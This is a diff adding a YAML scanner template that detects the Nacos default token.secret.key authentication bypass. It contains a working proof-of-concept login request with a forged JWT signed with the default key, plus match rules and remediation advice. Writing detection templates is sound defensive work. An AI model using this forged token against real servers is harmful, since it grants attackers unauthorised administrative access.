@@ -1,0 +1,73 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-3177
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: /nacos/v1/auth/users/login
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+      Authorization: Bearer eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJuYWNvcyIsImV4cCI6NDA3MDk1MzY0M30.XPfd1WnNHqQdu5-D734ishsizYCEbsQG7mVwdm4MyWg
+    PostData: username=nacos&password=1111
+    AdditionalParams: ""
+    Remark: 第1步：知识补全探测请求
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      "accessToken"
+      "tokenTtl"
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: CWE-284
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - unauth
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Nacos默认token.secret.key认证绕过漏洞
+    Description: |-
+      Nacos 是阿里巴巴推出来的一个新开源项目，是一个更易于构建云原生应用的动态服务发现、配置管理和服务管理平台。致力于帮助发现、配置和管理微服务。Nacos 提供了一组简单易用的特性集，可以快速实现动态服务发现、服务配置、服务元数据及流量管理。Nacos中发现影响Nacos = 2.1.0的问题，nacos在默认情况下未对token.secret.key进行修改，导致攻击者可以绕过密钥认证进入后台。
+      按预期响应特征判定：响应包含全部特征串（"accessToken"；"tokenTtl"）即判定。 依据：原文给出数据包与流程：token.secret.key 保持默认 SecretKey0123... 时可用公知POC伪造JWT（exp=4070953643）放入 Authorization 头，login 接口绕过校验返回 accessToken JSON（原文截图）；未绕过时返回403。证据取Nacos登录响应独有字段组合 accessToken+tokenTtl。
+      响应特征随版本/部署变化时漏报；命中后建议人工复核确认。
+    Solution: 为相关接口增加鉴权与访问控制；升级官方修复版本。
+    AffectedProducts: app.name="Nacos" - 特征
+  en:
+    Name: Nacostokensecretkey Unauthorized Access
+    Description: |-
+      Judged by expected response signature: all of "accessToken" / "tokenTtl".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Add authentication and access control to the affected endpoints; upgrade to the official fixed version.
+    AffectedProducts: Nacostokensecretkey
+PocType: yaml
+AddTime: 2026-11-01T00:00:00+08:00
+References: https://www.yuque.com/xiaokp7/ocvun2/gogu31bmyuu97h59
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
